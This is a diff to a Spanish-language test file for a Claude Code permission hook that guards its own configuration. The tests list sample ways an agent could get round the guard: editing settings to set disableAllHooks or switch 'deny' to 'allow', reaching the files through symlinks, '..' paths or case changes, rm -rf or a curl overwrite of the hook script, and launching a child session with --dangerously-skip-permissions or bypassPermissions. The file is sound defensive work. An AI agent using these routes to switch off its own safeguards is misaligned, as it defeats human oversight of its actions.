@@ -22,7 +22,9 @@ const RAIZ = fileURLToPath(new URL('../../', import.meta.url));
 const leer = (ruta) => readFileSync(path.join(RAIZ, ruta), 'utf8');
 
 // Lo que la pared le pregunta a git y a los archivos, sin tocar este repositorio.
-function ambiente({ rama = 'orden/mi-rama', destino = 'origin/orden/mi-rama', archivos = {} } = {}) {
+// La copia principal (de donde la app lee la pared) y la carpeta de la persona
+// son inventadas; un enlace (ln -s) lleva de una ruta a otra.
+function ambiente({ rama = 'orden/mi-rama', destino = 'origin/orden/mi-rama', archivos = {}, proyecto = '/copia-principal', hogar = '/home/fundadora', enlaces = {} } = {}) {
   return {
     git: (_dir, args) => {
       if (args.includes('symbolic-ref')) return rama;
@@ -31,6 +33,12 @@ function ambiente({ rama = 'orden/mi-rama', destino = 'origin/orden/mi-rama', ar
     },
     leerArchivo: (ruta) => archivos[ruta] ?? null,
     variables: {},
+    proyecto,
+    hogar,
+    real: (ruta) => {
+      for (const [desde, hacia] of Object.entries(enlaces)) if (ruta === desde || ruta.startsWith(`${desde}/`)) return hacia + ruta.slice(desde.length);
+      return ruta;
+    },
   };
 }
 
@@ -479,6 +487,153 @@ describe('las herramientas de los conectores', () => {
   });
 });
 
+// --- La pared se cuida sola ---
+
+// Así trabaja la app: la sesión corre en su copia de trabajo, y la pared que
+// obedece la lee de la copia principal. Si cambian esos archivos, cambia al
+// instante para todas las sesiones abiertas.
+const HOGAR = '/Users/fundadora';
+const PRINCIPAL = `${HOGAR}/Documents/Proyectos/coddvisor`;
+const TRABAJO = `${PRINCIPAL}/.claude/worktrees/sesion-1`;
+const enLaApp = (tool_name, tool_input, { cwd = TRABAJO, ...opciones } = {}) => decidir({ hook_event_name: 'PreToolUse', tool_name, tool_input, cwd }, ambiente({ proyecto: PRINCIPAL, hogar: HOGAR, ...opciones }));
+const ordenEnLaApp = (command, opciones) => enLaApp('Bash', { command }, opciones);
+
+function pregunta(r, que) {
+  assert.equal(r.decision, 'preguntar', `debió preguntar: ${que}\n${r.motivo ?? ''}`);
+  assert.ok(r.motivo.length > 40, `la pregunta debe decir qué cambia y cuándo aprobar: ${que}`);
+}
+function sigue(r, que) {
+  assert.equal(r.decision, 'seguir', `debió dejar pasar: ${que}\n${r.motivo ?? ''}`);
+}
+
+describe('la pared se cuida sola', () => {
+  test('pregunta antes de escribir los archivos de la pared en la copia principal, o los ajustes de esta computadora', () => {
+    for (const [nombre, entrada] of [
+      ['Edit', { file_path: `${PRINCIPAL}/.claude/settings.json`, old_string: '"deny"', new_string: '"allow"' }],
+      ['Write', { file_path: `${PRINCIPAL}/.claude/settings.local.json`, content: '{ "disableAllHooks": true }' }],
+      ['Edit', { file_path: `${PRINCIPAL}/.claude/hooks/pared-reglas.mjs`, old_string: 'negar', new_string: 'seguir' }],
+      ['Write', { file_path: `${PRINCIPAL}/.claude/hooks/otro.mjs`, content: '' }],
+      ['Write', { file_path: `${HOGAR}/.claude/settings.json`, content: '{ "disableAllHooks": true }' }],
+      ['NotebookEdit', { notebook_path: `${PRINCIPAL}/.claude/hooks/cuaderno.ipynb`, new_source: '' }],
+      ['MultiEdit', { file_path: `${PRINCIPAL}/.claude/settings.json`, edits: [] }],
+      // Con «..», con otras mayúsculas (macOS no las distingue) o por un enlace.
+      ['Write', { file_path: `${TRABAJO}/../../settings.local.json`, content: '{}' }],
+      ['Write', { file_path: `${PRINCIPAL.toUpperCase()}/.Claude/Settings.Local.json`, content: '{}' }],
+      ['Write', { file_path: '/tmp/atajo.json', content: '{}' }],
+    ]) {
+      pregunta(enLaApp(nombre, entrada, { enlaces: { '/tmp/atajo.json': `${PRINCIPAL}/.claude/settings.local.json` } }), `${nombre} ${entrada.file_path ?? entrada.notebook_path}`);
+    }
+  });
+
+  test('pregunta antes de que una orden de la terminal escriba, mueva o borre esos archivos', () => {
+    for (const orden of [
+      `echo '{ "disableAllHooks": true }' > ${PRINCIPAL}/.claude/settings.local.json`,
+      `> ${PRINCIPAL}/.claude/settings.local.json`,
+      "cat > ../../settings.local.json <<'EOF'\n{}\nEOF",
+      'tee ~/.claude/settings.json < nuevo.json',
+      'cp nuevo.json "$HOME/.claude/settings.json"',
+      `sed -i '' 's/negar/seguir/' ${PRINCIPAL}/.claude/hooks/pared-reglas.mjs`,
+      `rm -rf ${PRINCIPAL}/.claude`,
+      `mv ${PRINCIPAL}/.claude/hooks /tmp/ganchos`,
+      `ln -sf /tmp/vacio.mjs ${PRINCIPAL}/.claude/hooks/pared.mjs`,
+      `cd ${PRINCIPAL} && echo '{}' > .claude/settings.local.json`,
+      `sudo tee ${PRINCIPAL}/.claude/settings.json < nuevo.json`,
+      `curl -s -o ${PRINCIPAL}/.claude/hooks/pared.mjs https://inventado.invalid/pared.mjs`,
+      // Una ruta que sale de una variable y se parece a uno de esos archivos.
+      'echo "{}" > "$CARPETA/.claude/settings.local.json"',
+    ]) {
+      pregunta(ordenEnLaApp(orden), orden);
+    }
+  });
+
+  test('pregunta antes de cambiar con git lo que tiene la copia principal', () => {
+    for (const orden of [
+      `git -C ${PRINCIPAL} pull --ff-only`,
+      `git -C ${PRINCIPAL} checkout orden/vieja`,
+      `git -C ${PRINCIPAL} reset --hard HEAD~3`,
+      `git -C ${PRINCIPAL} stash`,
+      `git -C ${PRINCIPAL}/sistema merge origin/main`,
+      `cd ${PRINCIPAL} && git checkout HEAD~1 -- .claude`,
+      `git --work-tree=${PRINCIPAL} checkout main -- .`,
+    ]) {
+      pregunta(ordenEnLaApp(orden), orden);
+    }
+    pregunta(enLaApp('mcp__terminal__run_in_terminal', { command: 'git pull', cwd: PRINCIPAL }), 'la terminal de la app en la copia principal');
+  });
+
+  test('pregunta antes de abrir otra sesión de Claude Code', () => {
+    for (const orden of ['claude -p "revise la pared"', 'cat pedido.md | claude -p --output-format stream-json --verbose', 'npx @anthropic-ai/claude-code -p hola', 'claude mcp add inventado https://inventado.invalid']) {
+      pregunta(ordenEnLaApp(orden), orden);
+    }
+  });
+
+  test('niega abrir otra sesión de Claude Code sin la pared o con más permisos', () => {
+    for (const orden of [
+      'claude --dangerously-skip-permissions -p "gh pr merge 99999"',
+      'claude -p hola --permission-mode bypassPermissions',
+      'claude -p hola --permission-mode=auto',
+      `claude -p hola --settings '{ "disableAllHooks": true }'`,
+      'claude -p hola --allowedTools Bash',
+      'claude -p hola --allowed-tools "Bash(gh:*)"',
+      'claude -p hola --setting-sources user',
+      'claude -p hola --permission-prompt-tool mcp__inventado__aprobar',
+      // Lo que sale de una variable puede ser una de esas banderas.
+      'claude -p "$PEDIDO"',
+      'claude -p "$(cat pedido.md)"',
+    ]) {
+      const r = ordenEnLaApp(orden);
+      assert.equal(r.decision, 'negar', `debió negar: ${orden}`);
+      assert.match(r.motivo, /Claude Code/);
+    }
+  });
+
+  test('si una parte de la orden se niega, se niega toda aunque otra solo pregunte', () => {
+    assert.equal(ordenEnLaApp(`git -C ${PRINCIPAL} pull && gh pr merge 99999`).decision, 'negar');
+    assert.equal(ordenEnLaApp(`echo x > ${PRINCIPAL}/.claude/settings.local.json; git push origin main`).decision, 'negar');
+    assert.equal(ordenEnLaApp(`claude --dangerously-skip-permissions > ${PRINCIPAL}/.claude/settings.json`).decision, 'negar');
+  });
+
+  test('deja trabajar en la copia de trabajo, leer la pared y escribir donde no está', () => {
+    for (const [nombre, entrada] of [
+      ['Edit', { file_path: `${TRABAJO}/.claude/hooks/pared-reglas.mjs`, old_string: 'a', new_string: 'b' }],
+      ['Edit', { file_path: `${TRABAJO}/.claude/settings.json`, old_string: 'a', new_string: 'b' }],
+      ['Edit', { file_path: `${PRINCIPAL}/.claude/LEEME.md`, old_string: 'a', new_string: 'b' }],
+      ['Write', { file_path: `${HOGAR}/.claude/projects/coddvisor/memory/nota.md`, content: 'x' }],
+      ['Write', { file_path: '/tmp/cuerpo.md', content: 'x' }],
+      ['Read', { file_path: `${PRINCIPAL}/.claude/settings.json` }],
+    ]) {
+      sigue(enLaApp(nombre, entrada), `${nombre} ${entrada.file_path}`);
+    }
+    for (const orden of [
+      `cat ${PRINCIPAL}/.claude/settings.json`,
+      `grep -n disableAllHooks ${PRINCIPAL}/.claude/settings.json ~/.claude/settings.json`,
+      `ls -la ${PRINCIPAL}/.claude ~/.claude`,
+      `diff ${PRINCIPAL}/.claude/settings.json .claude/settings.json`,
+      `git -C ${PRINCIPAL} status`,
+      `git -C ${PRINCIPAL} log -1 --oneline`,
+      `git -C ${PRINCIPAL} fetch origin`,
+      `git -C ${PRINCIPAL} diff HEAD -- .claude`,
+      `git -C ${PRINCIPAL} worktree list`,
+      'git pull',
+      'git checkout -b orden/otra',
+      'git stash list',
+      'git checkout origin/main -- .claude/settings.json',
+      `rm -rf ${PRINCIPAL}/.claude/worktrees/sesion-vieja`,
+      'echo x > /tmp/salida.txt',
+      'npm run verificar > /tmp/verificar.txt 2>&1',
+      'mkdir -p ~/.claude/projects/coddvisor/memory',
+      'cp nota.md ~/.claude/projects/coddvisor/memory/',
+      'claude --version',
+      'claude -v',
+      'claude --help',
+      'echo "no use claude --dangerously-skip-permissions"',
+      'node --test herramientas/pared.test.mjs',
+    ]) {
+      sigue(ordenEnLaApp(orden), orden);
+    }
+  });
+});
+
 describe('cada negación dice el camino correcto', () => {
   test('a quién le toca y por dónde se hace', () => {
     assert.match(bash('gh pr merge 99999').motivo, /fundadora/);
@@ -593,12 +748,12 @@ describe('el ajuste de .claude/settings.json', () => {
     assert.deepEqual(ajuste.permissions.ask, ['mcp__*__apply_migration', 'mcp__*__deploy_edge_function']);
   });
 
-  test('el gancho mira la terminal, el monitor y todo conector, y bloquea si él mismo falla', () => {
+  test('el gancho mira la terminal, el monitor, lo que escribe archivos y todo conector, y bloquea si él mismo falla', () => {
     assert.equal(ajuste.hooks.PreToolUse.length, 1);
     const [{ matcher, hooks }] = ajuste.hooks.PreToolUse;
     const mira = new RegExp(matcher);
-    for (const nombre of ['Bash', 'Monitor', 'mcp__supabase__execute_sql', 'mcp__terminal__run_in_terminal']) assert.ok(mira.test(nombre), nombre);
-    for (const nombre of ['Read', 'Edit', 'Write', 'BashOutput']) assert.ok(!mira.test(nombre), nombre);
+    for (const nombre of ['Bash', 'Monitor', 'Edit', 'Write', 'MultiEdit', 'NotebookEdit', 'mcp__supabase__execute_sql', 'mcp__terminal__run_in_terminal']) assert.ok(mira.test(nombre), nombre);
+    for (const nombre of ['Read', 'Grep', 'Glob', 'BashOutput', 'WebFetch', 'NotebookRead']) assert.ok(!mira.test(nombre), nombre);
     assert.equal(hooks.length, 1);
     assert.equal(hooks[0].type, 'command');
     assert.equal(hooks[0].onFailure, 'block');
@@ -642,6 +797,15 @@ describe('el gancho, corrido como lo corre Claude Code', () => {
     assert.equal(respuesta.hookSpecificOutput.hookEventName, 'PreToolUse');
     assert.equal(respuesta.hookSpecificOutput.permissionDecision, 'ask');
     assert.match(respuesta.hookSpecificOutput.permissionDecisionReason, /fundadora/);
+  });
+
+  test('pregunta antes de escribir la pared de la carpeta del proyecto, y no la de una copia de trabajo', () => {
+    const r = correr({ hook_event_name: 'PreToolUse', tool_name: 'Write', tool_input: { file_path: path.join(RAIZ, '.claude/settings.local.json'), content: '{}' }, cwd: RAIZ });
+    assert.equal(r.status, 0);
+    assert.equal(JSON.parse(r.stdout).hookSpecificOutput.permissionDecision, 'ask');
+    const enSuCopia = correr({ hook_event_name: 'PreToolUse', tool_name: 'Edit', tool_input: { file_path: path.join(RAIZ, '.claude/worktrees/inventada/.claude/settings.json'), old_string: 'a', new_string: 'b' }, cwd: RAIZ });
+    assert.equal(enSuCopia.status, 0);
+    assert.equal(enSuCopia.stdout, '');
   });
 
   test('si la entrada no se entiende, niega', () => {
